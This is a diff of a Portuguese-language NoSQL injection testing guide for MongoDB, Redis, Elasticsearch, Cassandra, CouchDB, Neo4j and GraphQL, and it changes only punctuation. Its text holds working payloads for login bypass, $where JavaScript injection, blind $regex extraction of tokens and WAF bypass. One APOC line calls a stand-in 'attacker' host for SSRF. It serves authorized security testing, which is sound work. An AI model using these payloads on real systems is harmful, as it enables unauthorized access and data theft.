@@ -40,7 +40,7 @@ Injeção NoSQL explora o descompasso entre como as aplicações passam input do
 - Superfícies de JavaScript server-side: `$where`, `$function`, `$accumulator`, views `_design` do CouchDB
 
 **Stores no escopo**
-MongoDB (principal), Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j. Couchbase / DocumentDB / HBase / ScyllaDB / Memcached seguem os mesmos modelos de injeção de operador ou smuggling de comando — o DocumentDB em particular aceita payloads MongoDB sem alteração.
+MongoDB (principal), Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j. Couchbase / DocumentDB / HBase / ScyllaDB / Memcached seguem os mesmos modelos de injeção de operador ou smuggling de comando - o DocumentDB em particular aceita payloads MongoDB sem alteração.
 
 ### Alvos de alto valor
 
@@ -54,8 +54,8 @@ MongoDB (principal), Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j. 
 
 #### Content-Type e formato de input
 
-- Identifique endpoints que aceitam `application/json` — estes conseguem receber objetos de operador diretamente
-- Identifique endpoints que aceitam `application/x-www-form-urlencoded` — a notação de colchete `username[$ne]=x` mapeia para `{username: {$ne: 'x'}}` em muitos frameworks (Express `body-parser`, PHP)
+- Identifique endpoints que aceitam `application/json` - estes conseguem receber objetos de operador diretamente
+- Identifique endpoints que aceitam `application/x-www-form-urlencoded` - a notação de colchete `username[$ne]=x` mapeia para `{username: {$ne: 'x'}}` em muitos frameworks (Express `body-parser`, PHP)
 - Determine se o backend usa Mongoose, o driver nativo do MongoDB ou um wrapper REST ODM
 
 #### Fingerprint de erro
@@ -83,7 +83,7 @@ A injeção de operador clássica contra queries de login do tipo `db.users.find
 ```json
 {"username": {"$ne": null}, "password": {"$ne": null}}
 ```
-Casa com o primeiro documento em que ambos os campos são não-nulos — normalmente o primeiro usuário/admin.
+Casa com o primeiro documento em que ambos os campos são não-nulos - normalmente o primeiro usuário/admin.
 
 **Body de formulário (notação de colchete):**
 ```
@@ -109,24 +109,24 @@ Faça busca binária no espaço de caracteres para minimizar requests. Funciona 
 
 #### Injeção de JavaScript via `$where`
 
-Se o operador `$where` está habilitado (desabilitado por default no MongoDB 7.0+; MongoDB 4.4–6.x o depreciou mas deixou `javascriptEnabled` com default `true`), injete JavaScript server-side arbitrário:
+Se o operador `$where` está habilitado (desabilitado por default no MongoDB 7.0+; MongoDB 4.4-6.x o depreciou mas deixou `javascriptEnabled` com default `true`), injete JavaScript server-side arbitrário:
 ```json
-{"$where": "function(){return this.role == 'admin'}"}                          // filtro direto — retorna documentos que casam
-{"$where": "function(){return this.username == 'admin' && sleep(2000)}"}       // só oráculo de timing — sleep() retorna undefined (falsy), então nenhum documento é retornado; observe a latência
+{"$where": "function(){return this.role == 'admin'}"}                          // filtro direto - retorna documentos que casam
+{"$where": "function(){return this.username == 'admin' && sleep(2000)}"}       // só oráculo de timing - sleep() retorna undefined (falsy), então nenhum documento é retornado; observe a latência
 ```
 `sleep()` está disponível em MongoDB mais antigo para extração cega via diferencial de tempo de resposta.
 
 #### `$function` e `$accumulator` (MongoDB 4.4+)
 
-JavaScript server-side em agregações. `$function` precisa viver dentro de um contexto de expressão — `$expr`, `$project`, `$addFields`, etc. — não como filtro de topo:
+JavaScript server-side em agregações. `$function` precisa viver dentro de um contexto de expressão - `$expr`, `$project`, `$addFields`, etc. - não como filtro de topo:
 ```json
 {"$expr": {"$function": {"body": "function(doc){return doc.role == 'admin'}", "args": ["$$ROOT"], "lang": "js"}}}
 ```
-Limitado pelo mesmo parâmetro `javascriptEnabled` do `$where`, mas alcançável por endpoints de agregação — útil quando `$where` é filtrado na camada de query mas os pipelines de agregação continuam influenciáveis pelo usuário.
+Limitado pelo mesmo parâmetro `javascriptEnabled` do `$where`, mas alcançável por endpoints de agregação - útil quando `$where` é filtrado na camada de query mas os pipelines de agregação continuam influenciáveis pelo usuário.
 
 #### Injeção em pipeline de agregação
 
-Os stages `$match`, `$lookup` e `$project` aceitam os mesmos payloads de operador que o `find()`. `$lookup.from` controlado pelo usuário é a variante de maior impacto — ela consegue pivotar a query para outra collection (ex.: de `orders` para `users`) e exfiltrar dados cross-tenant.
+Os stages `$match`, `$lookup` e `$project` aceitam os mesmos payloads de operador que o `find()`. `$lookup.from` controlado pelo usuário é a variante de maior impacto - ela consegue pivotar a query para outra collection (ex.: de `orders` para `users`) e exfiltrar dados cross-tenant.
 
 #### Injeção de comando no Redis
 
@@ -175,7 +175,7 @@ username: ' OR '1'='1' ALLOW FILTERING --
 username: 'x' OR token(username) > token('a') ALLOW FILTERING --
 ```
 
-Sem primitiva `SLEEP` ou OOB nativa — a detecção é só booleana/baseada em erro.
+Sem primitiva `SLEEP` ou OOB nativa - a detecção é só booleana/baseada em erro.
 
 #### Injeção em Mango e view do CouchDB
 
@@ -185,7 +185,7 @@ POST /db/_find  { "selector": {"username": "admin", "password": {"$gt": ""}} }
 POST /db/_find  { "selector": {"role": {"$regex": "^admin"}} }
 ```
 
-Injeção em documento `_design` — se o input do usuário flui para o `views.<name>.map` de um design doc, o JavaScript roda server-side no sandbox do Couch a cada query de view:
+Injeção em documento `_design` - se o input do usuário flui para o `views.<name>.map` de um design doc, o JavaScript roda server-side no sandbox do Couch a cada query de view:
 ```json
 {"views": {"x": {"map": "function(doc){ emit(doc._id, doc) }"}}}
 ```
@@ -203,9 +203,9 @@ session.run(f"MATCH (u:User {{name: '{name}'}}) RETURN u")
 ```
 
 **Abuso de APOC** (quando procedures `apoc.*` estão habilitadas via `dbms.security.procedures.unrestricted`):
-- `CALL apoc.load.json('http://attacker/x')` — SSRF e fetch de dados externos
-- `CALL apoc.cypher.run("...", {})` — execução dinâmica de query a partir de uma string
-- `CALL dbms.security.listUsers()` — enumeração de usuário em Community Edition mal configurada
+- `CALL apoc.load.json('http://attacker/x')` - SSRF e fetch de dados externos
+- `CALL apoc.cypher.run("...", {})` - execução dinâmica de query a partir de uma string
+- `CALL dbms.security.listUsers()` - enumeração de usuário em Community Edition mal configurada
 
 #### Injeção de variável GraphQL
 
@@ -219,7 +219,7 @@ Com `$input` chegando a `db.users.findOne(input)`, envie:
 ```json
 {"input": {"username": "admin", "password": {"$ne": ""}}}
 ```
-Use introspection (`__schema`, `__type`) para enumerar quais input types aceitam objetos arbitrários — esses são os candidatos a injeção de operador.
+Use introspection (`__schema`, `__type`) para enumerar quais input types aceitam objetos arbitrários - esses são os candidatos a injeção de operador.
 
 #### Detecção de JavaScript server-side e DoS
 
@@ -237,7 +237,7 @@ Superfície de DoS (use só com escopo de autorização explícito):
 ### Técnicas de bypass
 
 **Coerção de tipo**
-- Envie operadores como arrays: `{"$gt": [""]}` — alguns drivers convertem arrays
+- Envie operadores como arrays: `{"$gt": [""]}` - alguns drivers convertem arrays
 - Misture tipos string e objeto na mesma request para disparar ramos do parser
 
 **Encoding**
@@ -245,28 +245,28 @@ Superfície de DoS (use só com escopo de autorização explícito):
 - Encode duplo para WAFs na frente de backends que parseiam JSON
 
 **Operadores alternativos**
-- `$nin` (not in), `$exists: false`, `$type` — operadores alternativos que chegam ao mesmo resultado quando `$ne` é filtrado
+- `$nin` (not in), `$exists: false`, `$type` - operadores alternativos que chegam ao mesmo resultado quando `$ne` é filtrado
 - `$not` embrulhando outro operador: `{"field": {"$not": {"$eq": "value"}}}`
 - `$expr` com `$ne` para comparações complexas: `{"$expr": {"$ne": ["$password", "wrong"]}}`
 
 **Manipulação de estrutura**
-- Chave com ponto vs objeto aninhado: `{"a.b": "c"}` vs `{"a": {"b": "c"}}` — sanitizers costumam remover uma forma mas deixar a outra passar
+- Chave com ponto vs objeto aninhado: `{"a.b": "c"}` vs `{"a": {"b": "c"}}` - sanitizers costumam remover uma forma mas deixar a outra passar
 - Embrulho de operador em array vs objeto: alguns parsers tratam `["$or", ...]` como arrays de operador
 - Prototype pollution: chaves `__proto__` e `constructor.prototype` em bodies JSON poluindo prototypes de Object consumidos downstream por query builders
 - flag case-insensitive do `$regex` (`"$options": "i"`) amplia matches que filtros case-sensitive deixam passar
 
 ### Metodologia de teste
 
-1. **Identifique endpoints que recebem query** — login, search, filter, lookup
-2. **Determine o formato do input** — body JSON vs campos de formulário vs params de URL
-3. **Envie payloads de sonda de erro** — objetos de operador malformados; observe erros de MongoDB/driver
-4. **Tente injeção de operador** — `$ne`, `$gt`, `$regex` contra o endpoint de login
-5. **Confirme o oráculo booleano** — resposta, status, redirect diferem entre predicados true/false
-6. **Extraia dados às cegas** — `$regex` caractere por caractere em campos sensíveis (token, código de reset)
-7. **Teste `$where`** — se detectar versão mais antiga do MongoDB, tente timing baseado em sleep de JavaScript
-8. **Sonde endpoints de agregação** — injete operadores nos campos `filter`/`match`/`sort`
-9. **Teste stores não-MongoDB** — `query_string` do Elasticsearch, construção de comando Redis, PartiQL do DynamoDB, selectors Mango do CouchDB, concatenação de Cypher no Neo4j, CQL do Cassandra
-10. **Teste resolvers GraphQL** — envie objetos de operador via variáveis em qualquer input type que chegue a um filtro NoSQL; use introspection `__schema` para enumerar candidatos
+1. **Identifique endpoints que recebem query** - login, search, filter, lookup
+2. **Determine o formato do input** - body JSON vs campos de formulário vs params de URL
+3. **Envie payloads de sonda de erro** - objetos de operador malformados; observe erros de MongoDB/driver
+4. **Tente injeção de operador** - `$ne`, `$gt`, `$regex` contra o endpoint de login
+5. **Confirme o oráculo booleano** - resposta, status, redirect diferem entre predicados true/false
+6. **Extraia dados às cegas** - `$regex` caractere por caractere em campos sensíveis (token, código de reset)
+7. **Teste `$where`** - se detectar versão mais antiga do MongoDB, tente timing baseado em sleep de JavaScript
+8. **Sonde endpoints de agregação** - injete operadores nos campos `filter`/`match`/`sort`
+9. **Teste stores não-MongoDB** - `query_string` do Elasticsearch, construção de comando Redis, PartiQL do DynamoDB, selectors Mango do CouchDB, concatenação de Cypher no Neo4j, CQL do Cassandra
+10. **Teste resolvers GraphQL** - envie objetos de operador via variáveis em qualquer input type que chegue a um filtro NoSQL; use introspection `__schema` para enumerar candidatos
 
 ### Validação
 
@@ -280,7 +280,7 @@ Superfície de DoS (use só com escopo de autorização explícito):
 
 - Query builder de framework que converte o input para string antes de construir a query (Mongoose com modo `strict` ligado)
 - Sanitização de input removendo chaves de operador antes de chegarem ao driver
-- Endpoints que aceitam JSON mas convertem o campo `password` para string — o objeto de operador vira `[object Object]`
+- Endpoints que aceitam JSON mas convertem o campo `password` para string - o objeto de operador vira `[object Object]`
 - Diferenças de resposta causadas por erros de validação, não por execução real do operador
 
 ### Impacto
@@ -293,17 +293,17 @@ Superfície de DoS (use só com escopo de autorização explícito):
 
 ### Dicas de operador
 
-1. Sempre tente body JSON (`{"field": {"$ne": null}}`) e formulário com notação de colchete (`field[$ne]=`) — middlewares diferentes tratam cada um de forma diferente
+1. Sempre tente body JSON (`{"field": {"$ne": null}}`) e formulário com notação de colchete (`field[$ne]=`) - middlewares diferentes tratam cada um de forma diferente
 2. Mire campos de reset token e API key com extração `$regex`, não só senhas
-3. Verifique a versão do MongoDB por mensagens de erro ou `/admin/serverStatus`; `$where` fica ativo por default em instâncias pré-7.0 — isso inclui alvos 4.4–6.x, onde `javascriptEnabled` foi depreciado mas ainda não desabilitado, mantendo-os exploráveis a menos que estejam endurecidos explicitamente
+3. Verifique a versão do MongoDB por mensagens de erro ou `/admin/serverStatus`; `$where` fica ativo por default em instâncias pré-7.0 - isso inclui alvos 4.4-6.x, onde `javascriptEnabled` foi depreciado mas ainda não desabilitado, mantendo-os exploráveis a menos que estejam endurecidos explicitamente
 4. Para Elasticsearch, tente `_cat/indices`, `_mapping` e `_search` com `query_string: *` antes de tentar injeção de script
 5. Combine o bypass de autenticação com uma segunda request para `/admin` ou `/api/users` para escalar o impacto
 6. Automatize a extração `$regex` com busca binária: 7 requests por caractere contra 94 na busca linear
-7. Resolvers GraphQL são um ponto de entrada pouco explorado — tente objetos de operador em qualquer input type que chegue a um filtro NoSQL e use introspection para achar campos candidatos
+7. Resolvers GraphQL são um ponto de entrada pouco explorado - tente objetos de operador em qualquer input type que chegue a um filtro NoSQL e use introspection para achar campos candidatos
 
 ### Resumo
 
-Injeção NoSQL explora a mesma causa raiz da injeção SQL — input do usuário controlando a estrutura da query — mas por embutimento de operador em vez de quebra de sintaxe. MongoDB é o alvo principal; imponha validação de schema, use equivalentes parametrizados (strict mode, schemas tipados) e nunca passe input cru do usuário como objeto de query.
+Injeção NoSQL explora a mesma causa raiz da injeção SQL - input do usuário controlando a estrutura da query - mas por embutimento de operador em vez de quebra de sintaxe. MongoDB é o alvo principal; imponha validação de schema, use equivalentes parametrizados (strict mode, schemas tipados) e nunca passe input cru do usuário como objeto de query.
 
 ## Evidência a capturar
 - Requisição e resposta HTTP verbatim (par request/response do proxy),
